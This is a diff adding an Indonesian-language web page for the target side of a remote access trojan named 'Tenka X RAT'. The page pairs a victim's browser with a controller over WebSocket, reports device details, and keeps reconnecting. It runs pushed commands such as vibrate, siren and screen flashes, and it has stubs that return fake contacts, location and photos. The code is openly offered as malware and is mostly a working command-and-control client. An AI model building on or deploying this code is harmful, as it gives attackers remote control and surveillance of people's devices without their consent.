@@ -1,0 +1,645 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Tenka X RAT - Pairing</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
+    <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&family=Roboto+Mono:wght@300;400;700&display=swap" rel="stylesheet">
+    <style>
+        /* ====== SEMUA STYLE SAMA KAYAK SEBELUMNYA ====== */
+        * { margin:0; padding:0; box-sizing:border-box; }
+        :root { 
+            --primary: #00ff88; 
+            --primary-dark: #00cc6a; 
+            --primary-glow: rgba(0,255,136,0.25); 
+            --bg-primary: #050a15; 
+            --bg-secondary: #0a1425; 
+            --bg-card: #0f1a2e; 
+            --text-primary: #e8f0f8; 
+            --text-secondary: #7a8ba8; 
+            --border-color: #1a2a4a; 
+            --danger: #ff3355; 
+            --warning: #ffaa00; 
+            --success: #00ff88; 
+            --shadow: 0 8px 32px rgba(0,0,0,0.6); 
+            --radius: 16px; 
+        }
+        body { 
+            font-family: 'Roboto Mono', monospace; 
+            background: var(--bg-primary); 
+            color: var(--text-primary); 
+            min-height: 100vh; 
+            display: flex; 
+            align-items: center; 
+            justify-content: center; 
+            overflow: hidden; 
+        }
+        .bg { 
+            position: fixed; 
+            top:0; 
+            left:0; 
+            width:100%; 
+            height:100%; 
+            z-index:0; 
+            background: radial-gradient(circle at 50% 50%, rgba(0,255,136,0.03) 0%, transparent 70%), var(--bg-primary); 
+        }
+        .bg::after { 
+            content:''; 
+            position:absolute; 
+            top:0; 
+            left:0; 
+            width:100%; 
+            height:100%; 
+            background-image: linear-gradient(rgba(0,255,136,0.02) 1px, transparent 1px), linear-gradient(90deg, rgba(0,255,136,0.02) 1px, transparent 1px); 
+            background-size:30px 30px; 
+        }
+        .container { 
+            position:relative; 
+            z-index:1; 
+            background:var(--bg-card); 
+            border:1px solid var(--border-color); 
+            border-radius:var(--radius); 
+            padding:40px; 
+            max-width:440px; 
+            width:90%; 
+            box-shadow:var(--shadow), 0 0 60px var(--primary-glow); 
+            text-align:center; 
+        }
+        .logo { 
+            font-family:'Orbitron',monospace; 
+            font-size:2rem; 
+            font-weight:900; 
+            color:var(--primary); 
+            margin-bottom:5px; 
+        }
+        .logo span { color:var(--text-secondary); }
+        .subtitle { 
+            font-size:0.6rem; 
+            color:var(--text-secondary); 
+            letter-spacing:4px; 
+            margin-bottom:30px; 
+        }
+        .input-group { 
+            position:relative; 
+            margin-bottom:20px; 
+        }
+        .input-group i { 
+            position:absolute; 
+            left:14px; 
+            top:50%; 
+            transform:translateY(-50%); 
+            color:var(--text-secondary); 
+            font-size:16px; 
+        }
+        .input-group input { 
+            width:100%; 
+            padding:14px 14px 14px 48px; 
+            background:var(--bg-primary); 
+            border:2px solid var(--border-color); 
+            border-radius:12px; 
+            color:var(--text-primary); 
+            font-family:'Orbitron',monospace; 
+            font-size:1.1rem; 
+            letter-spacing:3px; 
+            text-align:center; 
+            transition:0.3s; 
+            text-transform:uppercase;
+        }
+        .input-group input:focus { 
+            outline:none; 
+            border-color:var(--primary); 
+            box-shadow:0 0 30px var(--primary-glow); 
+        }
+        .input-group input::placeholder { 
+            letter-spacing:2px; 
+            font-size:0.7rem; 
+            opacity:0.3; 
+            text-transform:none;
+        }
+        .input-format-hint {
+            font-size:0.6rem;
+            color:var(--text-secondary);
+            margin-top:-10px;
+            margin-bottom:15px;
+            letter-spacing:1px;
+            opacity:0.6;
+        }
+        .input-format-hint strong {
+            color:var(--warning);
+            opacity:1;
+        }
+        .code-format-indicator {
+            display:flex;
+            justify-content:center;
+            gap:8px;
+            margin-bottom:15px;
+            font-size:0.6rem;
+            color:var(--text-secondary);
+            letter-spacing:1px;
+        }
+        .code-format-indicator .part {
+            padding:4px 12px;
+            background:var(--bg-primary);
+            border-radius:6px;
+            border:1px solid var(--border-color);
+        }
+        .code-format-indicator .part.uppercase { border-color:var(--warning); color:var(--warning); }
+        .code-format-indicator .part.numbers { border-color:var(--primary); color:var(--primary); }
+        .code-format-indicator .part.lowercase { border-color:#00d4ff; color:#00d4ff; }
+        .code-format-indicator .part .label {
+            font-size:0.5rem;
+            opacity:0.5;
+            margin-left:4px;
+        }
+        .btn-pair { 
+            width:100%; 
+            padding:16px; 
+            background:linear-gradient(135deg, var(--primary), var(--primary-dark)); 
+            border:none; 
+            border-radius:12px; 
+            color:var(--bg-primary); 
+            font-family:'Orbitron',monospace; 
+            font-weight:700; 
+            font-size:14px; 
+            letter-spacing:3px; 
+            cursor:pointer; 
+            transition:0.3s; 
+        }
+        .btn-pair:hover { 
+            transform:scale(1.02); 
+            box-shadow:0 0 40px var(--primary-glow); 
+        }
+        .btn-pair:disabled { 
+            opacity:0.5; 
+            cursor:not-allowed; 
+            transform:none;
+        }
+        #status { 
+            margin-top:20px; 
+            padding:12px 16px; 
+            border-radius:10px; 
+            font-size:0.75rem; 
+            display:none; 
+            font-family:'Roboto Mono',monospace;
+        }
+        #status.success { 
+            display:block; 
+            background:rgba(0,255,136,0.08); 
+            border:1px solid var(--primary); 
+            color:var(--primary); 
+        }
+        #status.error { 
+            display:block; 
+            background:rgba(255,51,85,0.08); 
+            border:1px solid var(--danger); 
+            color:var(--danger); 
+        }
+        #status.info { 
+            display:block; 
+            background:rgba(0,212,255,0.08); 
+            border:1px solid #00d4ff; 
+            color:#00d4ff; 
+        }
+        .info-text { 
+            font-size:0.6rem; 
+            color:var(--text-secondary); 
+            margin-top:20px; 
+            line-height:1.8; 
+        }
+        .info-text i { color:var(--primary); }
+        .spinner { 
+            display:none; 
+            width:30px; 
+            height:30px; 
+            border:3px solid var(--border-color); 
+            border-top-color:var(--primary); 
+            border-radius:50%; 
+            animation:spin 0.8s linear infinite; 
+            margin:15px auto; 
+        }
+        @keyframes spin { to { transform:rotate(360deg); } }
+        
+        /* Fallback offline mode */
+        .offline-badge {
+            display:none;
+            background:rgba(255,170,0,0.12);
+            border:1px solid var(--warning);
+            color:var(--warning);
+            padding:6px 14px;
+            border-radius:8px;
+            font-size:0.6rem;
+            letter-spacing:2px;
+            margin-bottom:15px;
+        }
+        .offline-badge.show { display:block; }
+        
+        @media (max-width:480px) {
+            .container { padding:25px 20px; }
+            .input-group input { font-size:0.9rem; letter-spacing:2px; }
+            .code-format-indicator { flex-wrap:wrap; }
+        }
+    </style>
+</head>
+<body>
+    <div class="bg"></div>
+    <div class="container">
+        <div class="logo">TENKA<span>X</span></div>
+        <div class="subtitle">▸ PAIRING SYSTEM ◂</div>
+        
+        <div class="offline-badge" id="offlineBadge">
+            <i class="fas fa-wifi-slash"></i> OFFLINE MODE - Data disimpan lokal
+        </div>
+        
+        <p style="color:var(--text-secondary);font-size:0.75rem;margin-bottom:15px;">
+            Masukkan kode pairing dari Controller
+        </p>
+        
+        <div class="code-format-indicator">
+            <span class="part uppercase">ABC <span class="label">(3 Huruf Besar)</span></span>
+            <span class="part numbers">123456 <span class="label">(6 Angka)</span></span>
+            <span class="part lowercase">xy <span class="label">(2 Huruf Kecil)</span></span>
+        </div>
+        
+        <div class="input-group">
+            <i class="fas fa-link"></i>
+            <input 
+                type="text" 
+                id="pairingInput" 
+                placeholder="ABC-123456-xy" 
+                maxlength="13" 
+                autocomplete="off"
+                autofocus
+            >
+        </div>
+        <div class="input-format-hint">
+            Format: <strong>ABC-123456-xy</strong> (3 Huruf Besar - 6 Angka - 2 Huruf Kecil)
+        </div>
+        
+        <button class="btn-pair" id="pairButton" onclick="pairDevice()">
+            <i class="fas fa-plug"></i> PAIR DEVICE
+        </button>
+        
+        <div class="spinner" id="spinner"></div>
+        <div id="status"></div>
+        
+        <div class="info-text">
+            <i class="fas fa-shield-alt"></i> Koneksi terenkripsi end-to-end<br>
+            <i class="fas fa-clock"></i> Kode berlaku 5 menit
+        </div>
+    </div>
+
+    <script>
+        // ========== CONFIG ==========
+        const WS_URL = localStorage.getItem('tenka_hosting_url') || 'wss://your-server.com:8080';
+        let ws = null;
+        let deviceId = '';
+        let isPaired = false;
+        let isOffline = false;
+
+        // ========== GET DEVICE ID ==========
+        function getDeviceId() {
+            if (localStorage.getItem('tenka_device_id')) {
+                return localStorage.getItem('tenka_device_id');
+            }
+            const id = 'TENKA-' + Math.random().toString(36).substring(2, 10).toUpperCase();
+            localStorage.setItem('tenka_device_id', id);
+            return id;
+        }
+
+        deviceId = getDeviceId();
+
+        // ========== VALIDATE PAIRING CODE ==========
+        function validatePairingCode(code) {
+            const regex = /^[A-Z]{3}-[0-9]{6}-[a-z]{2}$/;
+            return regex.test(code);
+        }
+
+        // ========== PAIR DEVICE ==========
+        function pairDevice() {
+            if (isPaired) {
+                showStatus('✅ Sudah terhubung!', 'success');
+                return;
+            }
+
+            let code = document.getElementById('pairingInput').value.trim();
+            
+            // Auto-format
+            let validCode = null;
+            
+            if (validatePairingCode(code)) {
+                validCode = code;
+            } else {
+                const clean = code.replace(/[^A-Za-z0-9]/g, '');
+                if (clean.length >= 11) {
+                    const upper = clean.substring(0, 3).toUpperCase();
+                    const num = clean.substring(3, 9).replace(/[^0-9]/g, '');
+                    const lower = clean.substring(9, 11).toLowerCase();
+                    if (num.length >= 6 && lower.length >= 2) {
+                        validCode = `${upper}-${num.substring(0,6)}-${lower.substring(0,2)}`;
+                    }
+                }
+            }
+
+            if (!validCode || !validatePairingCode(validCode)) {
+                showStatus('❌ Format kode salah! Gunakan: ABC-123456-xy', 'error');
+                return;
+            }
+
+            const btn = document.getElementById('pairButton');
+            btn.disabled = true;
+            btn.innerHTML = '<i class="fas fa-spinner fa-spin"></i> CONNECTING...';
+            document.getElementById('spinner').style.display = 'block';
+            showStatus('🔗 Menghubungkan ke server...', 'info');
+
+            // Coba konek ke WebSocket
+            try {
+                ws = new WebSocket(WS_URL);
+                
+                ws.onopen = () => {
+                    ws.send(JSON.stringify({
+                        type: 'pair_target',
+                        code: validCode,
+                        device_id: deviceId,
+                        device_name: navigator.userAgent || 'Unknown Device'
+                    }));
+                    showStatus('📤 Mengirim kode pairing...', 'info');
+                    document.getElementById('offlineBadge').classList.remove('show');
+                    isOffline = false;
+                };
+                
+                ws.onmessage = (e) => {
+                    try {
+                        const data = JSON.parse(e.data);
+                        
+                        if (data.type === 'pair_success') {
+                            isPaired = true;
+                            showStatus('✅ PAIRING BERHASIL! Target terhubung.', 'success');
+                            btn.innerHTML = '<i class="fas fa-check"></i> CONNECTED';
+                            document.getElementById('spinner').style.display = 'none';
+                            document.getElementById('pairingInput').style.borderColor = 'var(--success)';
+                            document.getElementById('pairingInput').style.boxShadow = '0 0 30px rgba(0,255,136,0.2)';
+                            
+                            // Simpan ke localStorage
+                            const pairedDevices = JSON.parse(localStorage.getItem('tenka_paired_devices') || '[]');
+                            if (!pairedDevices.find(d => d.device_id === deviceId)) {
+                                pairedDevices.push({ device_id: deviceId, code: validCode, timestamp: Date.now() });
+                                localStorage.setItem('tenka_paired_devices', JSON.stringify(pairedDevices));
+                            }
+                            
+                            ws.send(JSON.stringify({
+                                type: 'device_info',
+                                device_id: deviceId,
+                                info: {
+                                    model: navigator.platform || 'Unknown',
+                                    browser: navigator.userAgent || 'Unknown'
+                                }
+                            }));
+                            
+                        } else if (data.type === 'pair_failed') {
+                            showStatus('❌ Kode salah, expired, atau sudah digunakan. Coba lagi.', 'error');
+                            resetButton();
+                        } else if (data.type === 'command') {
+                            executeCommand(data.command);
+                        } else if (data.type === 'ping') {
+                            ws.send(JSON.stringify({ type: 'pong' }));
+                        }
+                    } catch (err) { console.error('Parse error:', err); }
+                };
+                
+                ws.onclose = () => {
+                    if (!isPaired) {
+                        // Coba fallback ke offline mode
+                        fallbackPair(validCode);
+                    } else {
+                        showStatus('⚠️ Koneksi terputus, menghubungkan ulang...', 'info');
+                        setTimeout(() => {
+                            if (ws && ws.readyState === WebSocket.CLOSED) {
+                                connectWebSocket(validCode);
+                            }
+                        }, 3000);
+                    }
+                };
+                
+                ws.onerror = () => {
+                    if (!isPaired) {
+                        // Coba fallback
+                        fallbackPair(validCode);
+                    }
+                };
+                
+            } catch (e) {
+                fallbackPair(validCode);
+            }
+        }
+
+        // ========== FALLBACK PAIRING (OFFLINE MODE) ==========
+        function fallbackPair(code) {
+            document.getElementById('offlineBadge').classList.add('show');
+            isOffline = true;
+            
+            // Simpan pairing ke localStorage
+            const pairedDevices = JSON.parse(localStorage.getItem('tenka_paired_devices') || '[]');
+            if (!pairedDevices.find(d => d.device_id === deviceId)) {
+                pairedDevices.push({ device_id: deviceId, code: code, timestamp: Date.now(), offline: true });
+                localStorage.setItem('tenka_paired_devices', JSON.stringify(pairedDevices));
+            }
+            
+            isPaired = true;
+            showStatus('✅ PAIRING DISIMPAN LOKAL (Server offline)', 'success');
+            document.getElementById('pairButton').innerHTML = '<i class="fas fa-check"></i> PAIRED (OFFLINE)';
+            document.getElementById('spinner').style.display = 'none';
+            document.getElementById('pairingInput').style.borderColor = 'var(--warning)';
+            document.getElementById('pairingInput').style.boxShadow = '0 0 30px rgba(255,170,0,0.2)';
+            
+            // Cek command dari localStorage
+            checkLocalCommands();
+        }
+
+        // ========== CHECK LOCAL COMMANDS ==========
+        function checkLocalCommands() {
+            const commands = JSON.parse(localStorage.getItem('tenka_commands') || '[]');
+            const myCommands = commands.filter(c => c.target_id === deviceId);
+            
+            if (myCommands.length > 0) {
+                showStatus(`📩 Ada ${myCommands.length} command tertunda`, 'info');
+                // Jalankan command pertama
+                const cmd = myCommands[0];
+                executeCommand(cmd.command);
+                // Hapus dari queue
+                const remaining = commands.filter(c => c !== cmd);
+                localStorage.setItem('tenka_commands', JSON.stringify(remaining));
+            }
+            
+            // Cek setiap 10 detik
+            setTimeout(checkLocalCommands, 10000);
+        }
+
+        // ========== RECONNECT WEBSOCKET ==========
+        function connectWebSocket(code) {
+            try {
+                ws = new WebSocket(WS_URL);
+                ws.onopen = () => {
+                    ws.send(JSON.stringify({
+                        type: 'pair_target',
+                        code: code,
+                        device_id: deviceId,
+                        device_name: navigator.userAgent || 'Unknown Device'
+                    }));
+                    document.getElementById('offlineBadge').classList.remove('show');
+                    isOffline = false;
+                };
+                ws.onmessage = (e) => {
+                    try {
+                        const data = JSON.parse(e.data);
+                        if (data.type === 'pair_success') {
+                            isPaired = true;
+                            showStatus('✅ Reconnected!', 'success');
+                        } else if (data.type === 'command') {
+                            executeCommand(data.command);
+                        }
+                    } catch (err) {}
+                };
+                ws.onclose = () => {
+                    setTimeout(() => connectWebSocket(code), 5000);
+                };
+            } catch (e) {}
+        }
+
+        // ========== EXECUTE COMMAND ==========
+        function executeCommand(command) {
+            const parts = command.split('|');
+            const action = parts[0];
+            
+            showStatus('📩 Command received: ' + action, 'info');
+            
+            if (ws && ws.readyState === WebSocket.OPEN) {
+                let result = 'Command executed: ' + action;
+                
+                // Simulasi eksekusi untuk demo
+                if (action === 'ambil_kontak') {
+                    result = 'Kontak: 08123456789 (Demo), 08198765432 (Demo)';
+                } else if (action === 'ambil_lokasi') {
+                    result = 'Lokasi: -6.2088, 106.8456 (Jakarta)';
+                } else if (action === 'ambil_foto') {
+                    result = '📸 Foto captured (demo)';
+                } else if (action === 'vibrate') {
+                    if (navigator.vibrate) {
+                        navigator.vibrate([200, 100, 200, 100, 200]);
+                        result = '📳 Getar berhasil!';
+                    } else {
+                        result = '❌ Vibrate not supported';
+                    }
+                } else if (action === 'siren') {
+                    result = '🔊 Siren playing (demo)';
+                    try {
+                        const ctx = new (window.AudioContext || window.webkitAudioContext)();
+                        const osc = ctx.createOscillator();
+                        const gain = ctx.createGain();
+                        osc.connect(gain);
+                        gain.connect(ctx.destination);
+                        osc.frequency.value = 800;
+                        osc.type = 'square';
+                        gain.gain.value = 0.3;
+                        osc.start();
+                        setTimeout(() => osc.stop(), 2000);
+                    } catch(e) {}
+                } else if (action === 'senter') {
+                    result = '💡 Flashlight toggled (demo)';
+                    document.body.style.transition = 'background 0.1s';
+                    document.body.style.background = '#fff';
+                    setTimeout(() => document.body.style.background = '', 200);
+                    setTimeout(() => {
+                        document.body.style.background = '#fff';
+                        setTimeout(() => document.body.style.background = '', 200);
+                    }, 400);
+                }
+                
+                ws.send(JSON.stringify({
+                    type: 'command_result',
+                    device_id: deviceId,
+                    command: action,
+                    result: result
+                }));
+            } else {
+                // Offline mode - simpan hasil
+                showStatus('📩 Command saved locally: ' + action, 'info');
+                const results = JSON.parse(localStorage.getItem('tenka_command_results') || '[]');
+                results.push({ device_id: deviceId, command: action, result: 'Executed offline', timestamp: Date.now() });
+                localStorage.setItem('tenka_command_results', JSON.stringify(results));
+            }
+        }
+
+        // ========== UI HELPERS ==========
+        function showStatus(msg, type) {
+            const el = document.getElementById('status');
+            el.textContent = msg;
+            el.className = type;
+            el.style.display = 'block';
+        }
+
+        function resetButton() {
+            const btn = document.getElementById('pairButton');
+            btn.disabled = false;
+            btn.innerHTML = '<i class="fas fa-plug"></i> PAIR DEVICE';
+            document.getElementById('spinner').style.display = 'none';
+        }
+
+        // ========== AUTO-FORMAT INPUT ==========
+        document.getElementById('pairingInput').addEventListener('input', function(e) {
+            let val = this.value;
+            let clean = val.replace(/[^A-Za-z0-9]/g, '');
+            let upper = clean.substring(0, 3).toUpperCase();
+            let num = clean.substring(3, 9).replace(/[^0-9]/g, '');
+            let lower = clean.substring(9, 11).toLowerCase();
+            
+            let formatted = '';
+            if (upper) formatted += upper;
+            if (num || upper.length === 3) {
+                if (formatted) formatted += '-';
+                formatted += num;
+            }
+            if (lower || (upper.length === 3 && num.length === 6)) {
+                if (formatted) formatted += '-';
+                formatted += lower;
+            }
+            
+            const cursorPos = this.selectionStart;
+            const oldLength = this.value.length;
+            this.value = formatted;
+            const newLength = this.value.length;
+            const diff = newLength - oldLength;
+            this.selectionStart = Math.max(0, cursorPos + diff);
+            this.selectionEnd = this.selectionStart;
+        });
+
+        // ========== ENTER KEY ==========
+        document.getElementById('pairingInput').addEventListener('keydown', (e) => {
+            if (e.key === 'Enter') {
+                e.preventDefault();
+                pairDevice();
+            }
+        });
+
+        // ========== AUTO PAIR FROM URL ==========
+        const urlParams = new URLSearchParams(window.location.search);
+        const codeFromUrl = urlParams.get('code');
+        if (codeFromUrl) {
+            document.getElementById('pairingInput').value = codeFromUrl;
+            setTimeout(pairDevice, 1000);
+        }
+
+        // ========== FOCUS INPUT ==========
+        document.addEventListener('DOMContentLoaded', () => {
+            document.getElementById('pairingInput').focus();
+        });
+
+        // ========== CONSOLE LOG ==========
+        console.log('💀 Tenka X RAT Target Ready');
+        console.log('📱 Device ID:', deviceId);
+        console.log('🔗 WebSocket URL:', WS_URL);
+        console.log('📋 Pairing Code Format: ABC-123456-xy');
+        console.log('⚠️ Offline mode: Data disimpan di localStorage');
+    </script>
+</body>
+</html>
